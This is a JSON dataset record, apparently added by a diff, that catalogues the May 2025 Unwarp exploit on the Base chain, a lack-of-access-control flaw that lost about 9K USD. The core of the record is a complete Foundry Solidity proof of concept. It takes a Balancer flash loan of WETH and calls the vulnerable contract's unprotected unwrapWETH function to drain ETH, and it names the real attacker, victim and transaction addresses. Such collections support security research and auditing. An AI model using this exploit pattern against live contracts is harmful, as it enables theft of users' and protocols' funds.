@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20250514_unwarp",
+  "slug": "unwarp_lackofaccesscon",
+  "vuln_type": "lack-of-access-control",
+  "protocol_name": "Unwarp",
+  "attack_date": "2025-05-14",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Unwarp - lack-of-access-control - Lost: 9K USD - Lost: 9K USD",
+  "poc_template": "//  SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.25;\n\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : ~9 K usdt\n// Original Attacker : https://basescan.org/address/0x5cc162c556092fe1d993b95d1b9e9ce58a11dbc9\n// Attack Contract : https://basescan.org/address/0x0c6a8c285d696d4d9b8dd4079a72a6460a4da05f\n// Vulnerable Contract: https://basescan.org/address/0x8befc1d90d03011a7d0b35b3a00ec50f8e014802\n// Attack Tx : https://app.blocksec.com/explorer/tx/base/0xac6f716c57bbb1a4c1e92f0a9531019ea2ecfcaea67794bbd27115d400ae9b41\n//author: test\n\ncontract Unwarp is Test {\n    IWETH private constant WETH = IWETH(payable(0x4200000000000000000000000000000000000006));\n    IBalancerVault vault = IBalancerVault(0xBA12222222228d8Ba445958a75a0704d566BF2C8);\n    address A=0x8bEfC1d90d03011a7d0b35B3a00eC50f8E014802;\n\n            \n\n    function setUp() public {\n        vm.createSelectFork(\"base\", 30210273);\n    }\n\n    function testExploit() public {\n        IERC20(WETH).approve(address(vault), type(uint256).max);\n        address[] memory assets = new address[](1);\n        assets[0] = address(WETH);\n        uint256[] memory amounts = new uint256[](1);\n        amounts[0] = 100852657473363426325;\n        bytes memory encodedata = abi.encode(address(this));\n\n        vault.flashLoan(address(this),assets,amounts,encodedata);\n         \n        emit log_named_decimal_uint(\"WETH Balance after the attack\",address(this).balance, 18);\n    }\n\n    function receiveFlashLoan(\n        address[] memory tokens,\n        uint256[] memory amounts,\n        uint256[] memory feeAmounts,\n        bytes memory userData\n    ) external {\n        WETH.transfer(address(A),100852657473363426325);\n        address(A).call(abi.encodeWithSignature(\"unwrapWETH(uint256,address)\",104833984375000000000 ,address(this)));\n        WETH.deposit{value: 100852657473363426325}();\n        WETH.transfer(address(vault),100852657473363426325);\n    }\n\n    fallback() external payable {}\n\n}\n\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2025-05/Unwarp_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "9K USD"
+  }
+}
